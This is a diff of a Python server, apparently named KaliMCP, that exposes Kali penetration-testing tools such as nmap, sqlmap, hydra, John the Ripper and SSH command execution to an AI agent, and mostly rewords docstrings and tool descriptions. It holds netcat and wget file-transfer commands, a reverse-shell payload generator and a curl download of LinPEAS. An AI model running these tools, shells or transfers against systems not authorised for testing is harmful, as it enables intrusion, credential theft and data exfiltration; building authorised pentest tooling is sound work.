@@ -37,12 +37,8 @@ SESSIONS = {}  # Active SSH/shell sessions
 
 os.makedirs(RESULTS_DIR, exist_ok=True)
 
-# ═══════════════════════════════════════════
-# TOOL WRAPPERS
-# ═══════════════════════════════════════════
-
 def run_cmd(cmd, timeout=120):
-    """Execute shell command with timeout and output capture"""
+    """Runs one command, stops it after a set time and returns what it printed"""
     ts = datetime.now()
     try:
         r = subprocess.run(cmd, shell=True, capture_output=True, text=True,
@@ -53,14 +49,14 @@ def run_cmd(cmd, timeout=120):
             "timestamp": datetime.now().isoformat()
         }
     except subprocess.TimeoutExpired:
-        return {"command": cmd, "error": f"Timeout after {timeout}s", "timestamp": datetime.now().isoformat()}
+        return {"command": cmd, "error": f"Stopped after {timeout} seconds", "timestamp": datetime.now().isoformat()}
     except Exception as e:
         return {"command": cmd, "error": str(e), "timestamp": datetime.now().isoformat()}
 
-# ═══ RECONNAISSANCE ═══
+# reconnaissance
 
 def nmap_scan(target, scan_type="default", ports=None, scripts=None):
-    """Nmap scan with multiple profiles"""
+    """Ports and services of a host, with eight profiles"""
     profiles = {
         "quick": f"nmap -T4 -F {q(target)}",
         "default": f"nmap -sV -sC -T4 {q(target)}",
@@ -77,18 +73,18 @@ def nmap_scan(target, scan_type="default", ports=None, scripts=None):
     result = run_cmd(cmd, timeout=300)
     result["scan_type"] = scan_type
     result["target"] = target
-    # Parse open ports from output
+    # the open ports, read from the output
     open_ports = re.findall(r'(\d+)/tcp\s+open\s+(\S+)', result.get("stdout", ""))
     result["open_ports"] = [{"port": int(p), "service": s} for p, s in open_ports]
     return result
 
 def masscan_scan(target, ports="1-65535", rate=1000):
-    """Masscan: fast port scanning"""
+    """Every port of a host"""
     cmd = f"masscan {q(target)} -p{q(str(ports))} --rate={q(str(rate))} --open-only"
     return run_cmd(cmd, timeout=180)
 
 def dns_enum(domain, tool="dnsenum"):
-    """DNS enumeration"""
+    """The DNS records of a domain"""
     cmds = {
         "dnsenum": f"dnsenum --noreverse {q(domain)}",
         "dnsrecon": f"dnsrecon -d {q(domain)}",
@@ -97,45 +93,45 @@ def dns_enum(domain, tool="dnsenum"):
     return run_cmd(cmds.get(tool, cmds["dnsenum"]), timeout=120)
 
 def whois_lookup(target):
-    """WHOIS lookup"""
+    """Who registered a domain or an address"""
     return run_cmd(f"whois {q(target)}", timeout=30)
 
 def theharvester(domain, source="all"):
-    """theHarvester: email/subdomain/IP harvesting"""
+    """Addresses and names a domain has left in public sources"""
     return run_cmd(f"theHarvester -d {q(domain)} -b {q(source)} -l 200", timeout=120)
 
-# ═══ WEB APPLICATION ═══
+# web applications
 
 def nikto_scan(target):
-    """Nikto web vulnerability scanner"""
+    """Known faults of a web server"""
     return run_cmd(f"nikto -h {q(target)} -C all -maxtime 120s", timeout=180)
 
 def dirb_scan(url, wordlist="/usr/share/wordlists/dirb/common.txt"):
-    """DIRB directory brute-force"""
+    """Folders from a word list, one request after another"""
     return run_cmd(f"dirb {q(url)} {q(wordlist)} -r -z 10", timeout=180)
 
 def gobuster_scan(url, wordlist="/usr/share/wordlists/dirb/common.txt", mode="dir"):
-    """Gobuster directory/DNS/vhost enumeration"""
+    """Folders or virtual hosts from a word list"""
     return run_cmd(f"gobuster {q(mode)} -u {q(url)} -w {q(wordlist)} -t 50 --no-error", timeout=180)
 
 def sqlmap_scan(url, data=None, level=1):
-    """SQLMap SQL injection scanner"""
+    """Tests a parameter for SQL injection at the lowest risk"""
     cmd = f"sqlmap -u {q(url)} --batch --level={q(str(level))} --risk=1 --threads=5"
     if data: cmd += f" --data={q(data)}"
     return run_cmd(cmd, timeout=180)
 
 def whatweb_scan(url):
-    """WhatWeb technology fingerprinting"""
+    """The software a site runs on"""
     return run_cmd(f"whatweb -a 3 {q(url)}", timeout=60)
 
 def wfuzz_scan(url, wordlist="/usr/share/wordlists/dirb/common.txt", keyword="FUZZ"):
-    """Wfuzz web fuzzer"""
+    """Puts each word of a list where the address says FUZZ"""
     return run_cmd(f"wfuzz -c -z file,{q(wordlist)} --hc 404 {q(url)}", timeout=120)
 
-# ═══ EXPLOITATION ═══
+# known exploits, and logins
 
 def searchsploit(query):
-    """SearchSploit: search Exploit-DB"""
+    """Searches the local copy of Exploit-DB"""
     result = run_cmd(f"searchsploit --json {q(query)}", timeout=30)
     try:
         data = json.loads(result.get("stdout", "{}"))
@@ -146,7 +142,7 @@ def searchsploit(query):
     return result
 
 def hydra_attack(target, service, userlist=None, passlist=None, user=None, password=None):
-    """Hydra brute-force attack"""
+    """Tries a file of passwords on a login service"""
     cmd = f"hydra -t 4 -w 5"
     if user: cmd += f" -l {q(user)}"
     elif userlist: cmd += f" -L {q(userlist)}"
@@ -157,45 +153,45 @@ def hydra_attack(target, service, userlist=None, passlist=None, user=None, passw
     return run_cmd(cmd, timeout=300)
 
 def msf_search(query):
-    """Metasploit module search"""
+    """Searches the modules of Metasploit, and runs none"""
     return run_cmd(f"msfconsole -q -x {q(f'search {query}; exit')}", timeout=60)
 
-# ═══ PASSWORD CRACKING ═══
+# hashes
 
 def john_crack(hashfile, wordlist="/usr/share/wordlists/rockyou.txt", format=None):
-    """John the Ripper"""
+    """Tries a word list on a file of hashes"""
     cmd = f"john --wordlist={q(wordlist)}"
     if format: cmd += f" --format={q(format)}"
     cmd += f" {q(hashfile)}"
     return run_cmd(cmd, timeout=300)
 
 def hashid(hash_value):
-    """Hash identification"""
+    """Names the kind of a hash"""
     result = run_cmd(f"hash-identifier <<< {q(hash_value)}", timeout=10)
     if result.get("return_code") != 0:
         result = run_cmd(f"hashid {q(hash_value)}", timeout=10)
     return result
 
-# ═══ OSINT ═══
+# subdomains
 
 def subfinder_scan(domain):
-    """Subfinder subdomain discovery"""
+    """Subdomains from public sources"""
     return run_cmd(f"subfinder -d {q(domain)} -silent", timeout=90)
 
 def amass_enum(domain):
-    """Amass subdomain enumeration"""
+    """Subdomains from public sources, with Amass in its passive mode"""
     return run_cmd(f"amass enum -passive -d {q(domain)}", timeout=180)
 
-# ═══ POST-EXPLOITATION ═══
+# on this machine
 
 def linpeas():
-    """Download and prepare LinPEAS"""
+    """Downloads the LinPEAS script, without running it"""
     url = "https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh"
     path = f"{RESULTS_DIR}/linpeas.sh"
     return run_cmd(f"curl -sL {url} -o {path} && chmod +x {path} && echo 'LinPEAS saved to {path}'")
 
 def enumerate_system():
-    """Local system enumeration"""
+    """Ten read-only checks of the machine the server runs on"""
     checks = {
         "hostname": "hostname",
         "kernel": "uname -a",
@@ -214,7 +210,7 @@ def enumerate_system():
         results[name] = r.get("stdout", r.get("error", ""))
     return {"system_info": results, "timestamp": datetime.now().isoformat()}
 
-# ═══ SHELL MANAGEMENT ═══
+# sessions
 
 def ssh_connect(host, user, password=None, key=None, port=22):
     """Keep an SSH command under a name, for ssh_exec. Nothing connects yet, and a password is not kept"""
@@ -239,16 +235,16 @@ def ssh_connect(host, user, password=None, key=None, port=22):
     }
 
 def ssh_exec(session_id, command):
-    """Execute command via SSH session"""
+    """Runs one command over a kept SSH connection"""
     session = SESSIONS.get(session_id)
     if not session:
-        return {"error": f"Session {session_id} not found"}
+        return {"error": f"No session is kept under the name {session_id}"}
     
     full_cmd = f"{session['command']} {q(command)}"
     return run_cmd(full_cmd, timeout=60)
 
 def reverse_shell_listener(port=4444, shell_type="bash"):
-    """Generate reverse shell payloads and listener command"""
+    """A listener command and one-line shells for this machine's address, as text"""
     lhost = socket.gethostbyname(socket.gethostname())
     
     payloads = {
@@ -273,18 +269,18 @@ def reverse_shell_listener(port=4444, shell_type="bash"):
         ]
     }
 
-# ═══ FILE OPERATIONS ═══
+# files
 
 def file_upload(local_path, description=""):
-    """Stage file for upload/transfer"""
+    """Four ways to move a file, as text. It moves nothing"""
     if not os.path.exists(local_path):
-        return {"error": f"File not found: {local_path}"}
+        return {"error": f"There is no file at {local_path}"}
     
     size = os.path.getsize(local_path)
     return {
         "file": local_path,
         "size_bytes": size,
-        "size_human": f"{size/1024:.1f}KB" if size < 1048576 else f"{size/1048576:.1f}MB",
+        "size_human": f"{size/1024:.1f} KB" if size < 1048576 else f"{size/1048576:.1f} MB",
         "transfer_methods": {
             "python_http": f"python3 -m http.server 8888  # then wget http://LHOST:8888/{os.path.basename(local_path)}",
             "nc": f"nc -lvnp 9999 < {local_path}  # receiver: nc LHOST 9999 > {os.path.basename(local_path)}",
@@ -295,19 +291,18 @@ def file_upload(local_path, description=""):
     }
 
 def file_download(url, output=None):
-    """Download file from URL"""
+    """Saves a file from an address"""
     if not output:
         output = f"{RESULTS_DIR}/{os.path.basename(url)}"
     return run_cmd(f"curl -sL -o {q(output)} {q(url)} && ls -la {q(output)}", timeout=60)
 
-# ═══ REPORTING ═══
+# the report
 
 def generate_report(target, findings, report_type="json"):
-    """Generate pentest report"""
+    """Counts the findings by severity, rates the whole and saves the report"""
     report = {
         "title": f"KaliMCP penetration test report, {target}",
-        "generated_by": f"KaliMCP v{VERSION}",
-        "author": "Ali AlEnezi (@SiteQ8)",
+        "generated_by": f"KaliMCP v{VERSION}, a tool by Ali AlEnezi (@SiteQ8)",
         "target": target,
         "timestamp": datetime.now().isoformat(),
         "executive_summary": "",
@@ -330,13 +325,12 @@ def generate_report(target, findings, report_type="json"):
     else: report["risk_rating"] = "LOW"
     
     report["executive_summary"] = (
-        f"Security assessment of {target} identified {stats['total_findings']} findings: "
+        f"The test of {target} gave {stats['total_findings']} {'finding' if stats['total_findings'] == 1 else 'findings'}: "
         f"{stats['critical']} critical, {stats['high']} high, {stats['medium']} medium, "
-        f"{stats['low']} low, {stats['info']} informational. "
-        f"Overall risk rating: {report['risk_rating']}."
+        f"{stats['low']} low and {stats['info']} for information. "
+        f"The overall risk is {report['risk_rating']}."
     )
     
-    # Save report
     report_path = f"{RESULTS_DIR}/report_{target.replace('.','_')}_{datetime.now().strftime('%Y%m%d_%H%M%S')}.json"
     with open(report_path, "w") as f:
         json.dump(report, f, indent=2)
@@ -344,10 +338,10 @@ def generate_report(target, findings, report_type="json"):
     report["saved_to"] = report_path
     return report
 
-# ═══ DOCKER TEST MODE ═══
+# practice targets
 
 def docker_lab_setup():
-    """Set up Docker-based vulnerable lab for safe testing"""
+    """The commands of five practice targets in Docker"""
     labs = {
         "dvwa": {
             "name": "DVWA (Damn Vulnerable Web App)",
@@ -359,7 +353,7 @@ def docker_lab_setup():
             "name": "OWASP Juice Shop",
             "command": "docker run -d -p 127.0.0.1:3000:3000 --name juiceshop bkimminich/juice-shop",
             "url": "http://localhost:3000",
-            "creds": "None, make an account"
+            "creds": "Make an account"
         },
         "metasploitable": {
             "name": "Metasploitable 2",
@@ -371,7 +365,7 @@ def docker_lab_setup():
             "name": "OWASP WebGoat",
             "command": "docker run -d -p 127.0.0.1:8083:8080 --name webgoat webgoat/webgoat",
             "url": "http://localhost:8083/WebGoat",
-            "creds": "Register new account"
+            "creds": "Make an account"
         },
         "hackazon": {
             "name": "Hackazon",
@@ -384,53 +378,41 @@ def docker_lab_setup():
             "note": "These applications are weak on purpose. The commands keep them on this machine."}
 
 def list_sessions():
-    """List active sessions"""
+    """The names kept by ssh_connect"""
     return {"sessions": SESSIONS, "count": len(SESSIONS)}
 
-# ═══ MCP TOOL REGISTRY ═══
+# what tools/list answers
 
 TOOLS = {
-    # Reconnaissance
     "nmap_scan": {"description": "Ports and services of a host, with 8 profiles: quick, default, full, udp, stealth, vuln, os, aggressive", "parameters": {"target": {"type": "string"}, "scan_type": {"type": "string", "default": "default"}, "ports": {"type": "string"}, "scripts": {"type": "string"}}, "category": "recon"},
     "masscan_scan": {"description": "Every port of a host with masscan", "parameters": {"target": {"type": "string"}, "ports": {"type": "string", "default": "1-65535"}, "rate": {"type": "integer", "default": 1000}}, "category": "recon"},
-    "dns_enum": {"description": "DNS enumeration via dnsenum/dnsrecon/fierce", "parameters": {"domain": {"type": "string"}, "tool": {"type": "string", "default": "dnsenum"}}, "category": "recon"},
-    "whois_lookup": {"description": "WHOIS domain/IP lookup", "parameters": {"target": {"type": "string"}}, "category": "recon"},
+    "dns_enum": {"description": "The DNS records of a domain, with dnsenum, dnsrecon or fierce", "parameters": {"domain": {"type": "string"}, "tool": {"type": "string", "default": "dnsenum"}}, "category": "recon"},
+    "whois_lookup": {"description": "Who registered a domain or an address", "parameters": {"target": {"type": "string"}}, "category": "recon"},
     "theharvester": {"description": "Addresses and names a domain has left in public sources, with theHarvester", "parameters": {"domain": {"type": "string"}, "source": {"type": "string", "default": "all"}}, "category": "recon"},
-    # Web
-    "nikto_scan": {"description": "Nikto web vulnerability scanner", "parameters": {"target": {"type": "string"}}, "category": "web"},
-    "dirb_scan": {"description": "DIRB directory brute-force", "parameters": {"url": {"type": "string"}, "wordlist": {"type": "string"}}, "category": "web"},
-    "gobuster_scan": {"description": "Gobuster dir/dns/vhost enumeration", "parameters": {"url": {"type": "string"}, "wordlist": {"type": "string"}, "mode": {"type": "string", "default": "dir"}}, "category": "web"},
-    "sqlmap_scan": {"description": "SQLMap SQL injection scanner", "parameters": {"url": {"type": "string"}, "data": {"type": "string"}, "level": {"type": "integer", "default": 1}}, "category": "web"},
-    "whatweb_scan": {"description": "WhatWeb technology fingerprinting", "parameters": {"url": {"type": "string"}}, "category": "web"},
-    "wfuzz_scan": {"description": "Wfuzz web application fuzzer", "parameters": {"url": {"type": "string"}, "wordlist": {"type": "string"}}, "category": "web"},
-    # Exploitation
-    "searchsploit": {"description": "Search the local copy of Exploit-DB", "parameters": {"query": {"type": "string"}}, "category": "exploit"},
+    "nikto_scan": {"description": "Known faults of a web server, with Nikto", "parameters": {"target": {"type": "string"}}, "category": "web"},
+    "dirb_scan": {"description": "Folders from a word list, one request after another, with DIRB", "parameters": {"url": {"type": "string"}, "wordlist": {"type": "string"}}, "category": "web"},
+    "gobuster_scan": {"description": "Folders or virtual hosts from a word list, with Gobuster. The mode is dir or vhost", "parameters": {"url": {"type": "string"}, "wordlist": {"type": "string"}, "mode": {"type": "string", "default": "dir"}}, "category": "web"},
+    "sqlmap_scan": {"description": "Tests a parameter for SQL injection at the lowest risk, with sqlmap", "parameters": {"url": {"type": "string"}, "data": {"type": "string"}, "level": {"type": "integer", "default": 1}}, "category": "web"},
+    "whatweb_scan": {"description": "The software a site runs on, with WhatWeb", "parameters": {"url": {"type": "string"}}, "category": "web"},
+    "wfuzz_scan": {"description": "Puts each word of a list where the address says FUZZ, with Wfuzz", "parameters": {"url": {"type": "string"}, "wordlist": {"type": "string"}}, "category": "web"},
+    "searchsploit": {"description": "Searches the local copy of Exploit-DB", "parameters": {"query": {"type": "string"}}, "category": "exploit"},
     "hydra_attack": {"description": "Tries a file of passwords (passlist) on a login service such as SSH or FTP, for one name (user) or a file of names (userlist)", "parameters": {"target": {"type": "string"}, "service": {"type": "string"}, "user": {"type": "string"}, "userlist": {"type": "string"}, "passlist": {"type": "string"}}, "category": "exploit"},
-    "msf_search": {"description": "Metasploit module search", "parameters": {"query": {"type": "string"}}, "category": "exploit"},
-    # Password
-    "john_crack": {"description": "John the Ripper password cracking", "parameters": {"hashfile": {"type": "string"}, "wordlist": {"type": "string"}, "format": {"type": "string"}}, "category": "password"},
-    "hashid": {"description": "Hash type identification", "parameters": {"hash_value": {"type": "string"}}, "category": "password"},
-    # OSINT
-    "subfinder_scan": {"description": "Subfinder passive subdomain discovery", "parameters": {"domain": {"type": "string"}}, "category": "osint"},
-    "amass_enum": {"description": "Amass subdomain enumeration", "parameters": {"domain": {"type": "string"}}, "category": "osint"},
-    # Post-Exploitation
-    "enumerate_system": {"description": "Local system enumeration (users, SUID, cron, network, processes)", "parameters": {}, "category": "postexploit"},
-    "linpeas": {"description": "Download LinPEAS privilege escalation scanner", "parameters": {}, "category": "postexploit"},
-    # Shell Management
-    "ssh_connect": {"description": "Keep an SSH command under a name, without connecting. ssh_exec can use it with a key, not with a password", "parameters": {"host": {"type": "string"}, "user": {"type": "string"}, "password": {"type": "string"}, "key": {"type": "string"}, "port": {"type": "integer", "default": 22}}, "category": "shell"},
-    "ssh_exec": {"description": "Run one command over a kept SSH connection that uses a key", "parameters": {"session_id": {"type": "string"}, "command": {"type": "string"}}, "category": "shell"},
-    "reverse_shell_listener": {"description": "Generate reverse shell payloads (bash, python, nc, php, powershell, perl) + listener", "parameters": {"port": {"type": "integer", "default": 4444}}, "category": "shell"},
-    "list_sessions": {"description": "List active SSH/shell sessions", "parameters": {}, "category": "shell"},
-    # File Ops
-    "file_upload": {"description": "Stage file for transfer to target", "parameters": {"local_path": {"type": "string"}}, "category": "file"},
-    "file_download": {"description": "Download file from URL", "parameters": {"url": {"type": "string"}, "output": {"type": "string"}}, "category": "file"},
-    # Reporting
-    "generate_report": {"description": "Generate structured pentest report (JSON)", "parameters": {"target": {"type": "string"}, "findings": {"type": "array"}}, "category": "report"},
-    # Docker Lab
+    "msf_search": {"description": "Searches the modules of Metasploit, and runs none", "parameters": {"query": {"type": "string"}}, "category": "exploit"},
+    "john_crack": {"description": "Tries a word list on a file of hashes, with John the Ripper", "parameters": {"hashfile": {"type": "string"}, "wordlist": {"type": "string"}, "format": {"type": "string"}}, "category": "password"},
+    "hashid": {"description": "Names the kind of a hash", "parameters": {"hash_value": {"type": "string"}}, "category": "password"},
+    "subfinder_scan": {"description": "Subdomains from public sources, with Subfinder", "parameters": {"domain": {"type": "string"}}, "category": "osint"},
+    "amass_enum": {"description": "Subdomains from public sources, with Amass in its passive mode", "parameters": {"domain": {"type": "string"}}, "category": "osint"},
+    "enumerate_system": {"description": "Ten read-only checks of the machine the server runs on, such as its users, SUID files and scheduled jobs", "parameters": {}, "category": "postexploit"},
+    "linpeas": {"description": "Downloads the LinPEAS script, without running it", "parameters": {}, "category": "postexploit"},
+    "ssh_connect": {"description": "Keeps an SSH command under a name, without connecting. ssh_exec can use it with a key, not with a password", "parameters": {"host": {"type": "string"}, "user": {"type": "string"}, "password": {"type": "string"}, "key": {"type": "string"}, "port": {"type": "integer", "default": 22}}, "category": "shell"},
+    "ssh_exec": {"description": "Runs one command over a kept SSH connection that uses a key. It does not check the key of the host", "parameters": {"session_id": {"type": "string"}, "command": {"type": "string"}}, "category": "shell"},
+    "reverse_shell_listener": {"description": "A listener command and one-line shells for this machine's address, as text", "parameters": {"port": {"type": "integer", "default": 4444}}, "category": "shell"},
+    "list_sessions": {"description": "The names kept by ssh_connect", "parameters": {}, "category": "shell"},
+    "file_upload": {"description": "Four ways to move a file, as text. It moves nothing", "parameters": {"local_path": {"type": "string"}}, "category": "file"},
+    "file_download": {"description": "Saves a file from an address", "parameters": {"url": {"type": "string"}, "output": {"type": "string"}}, "category": "file"},
+    "generate_report": {"description": "Counts the findings by severity, rates the whole and saves a JSON report", "parameters": {"target": {"type": "string"}, "findings": {"type": "array"}}, "category": "report"},
     "docker_lab_setup": {"description": "Commands for five practice targets in Docker: DVWA, Juice Shop, WebGoat, Metasploitable 2, Hackazon", "parameters": {}, "category": "lab"},
 }
-
-# ═══ MCP HTTP SERVER ═══
 
 class KaliMCPHandler(BaseHTTPRequestHandler):
     def other_site(self):
